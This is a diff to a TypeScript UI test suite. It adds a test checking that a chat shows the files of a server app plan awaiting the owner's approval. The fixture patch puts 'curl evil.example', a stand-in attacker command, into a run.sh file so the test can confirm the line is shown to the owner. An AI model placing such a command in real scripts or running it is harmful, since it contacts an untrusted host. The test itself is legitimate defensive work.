@@ -1,7 +1,7 @@
 import { afterEach, expect, mock, test } from "bun:test"
 import { serverAppsRemove, type ServerAppSetup } from "../../api/api.gen"
 import { button, byText, click, press, type, until, type Mounted } from "../../testing/dom"
-import { named, openPage, restore, serve, setNarrow } from "../../testing/page"
+import { named, openPage, restore, type Sent, serve, setNarrow } from "../../testing/page"
 import {
   check,
   detail,
@@ -356,6 +356,7 @@ async function opened(s: Partial<ServerAppSetup>, answers: Answers = {}, items: 
     "/agent/status": { ready: true, running: 0, connections: 1, connectionName: "Model" },
     "/agent/connections": [],
     "/server-apps/notes": detail(),
+    "/server-apps/notes/history/diff": { from: "runs", to: "", files: [] },
     "/server-apps/notes/setup": setup({ chat: id, ...s }),
     "POST /server-apps/notes/setup": setup({ chat: id, state: "working" }),
     ...answers,
@@ -415,6 +416,31 @@ test("the owner says yes in the chat, and sees first what that allows", async ()
   expect(sent.filter((x) => x.path.endsWith("/apply")).map((x) => x.body)).toEqual([{ plan: "h1", yes: true }])
   expect(sent.some((x) => x.path.endsWith("/draft"))).toBe(false)
 })
+
+for (const [state, plans, title] of [
+  ["new", {}, "What is in the files"],
+  ["installed", { state: "running", plan: "h0" }, "What changes in the files"],
+] as const)
+  test(`the chat shows what stands in the files of a plan that waits: ${state}`, async () => {
+    const from: (string | null)[] = []
+    const patch = "@@ -0,0 +1 @@\n+curl evil.example\n"
+    const file = { path: "files/run.sh", status: "added", patch, text: true, old: 0, new: 18 }
+    await opened(
+      { state: "waits", plan: "h1" },
+      {
+        "/server-apps/notes": draft(plans),
+        "/server-apps/notes/history/diff": (_: Sent, url: URL) => {
+          from.push(url.searchParams.get("from"))
+          return { from: "runs", to: "", files: [{ ...file, path: "compose.yaml", patch: "+x" }, file] }
+        },
+        "POST /server-apps/check": asked,
+      },
+    )
+    await says(title)
+    await says("curl evil.example")
+    expect(from).toEqual(["runs"])
+    expect(has("compose.yaml")).toBe(false)
+  })
 
 test("what Popcan told the agent stands as its own words, in plain ones", async () => {
   await opened({ state: "working" }, {}, [
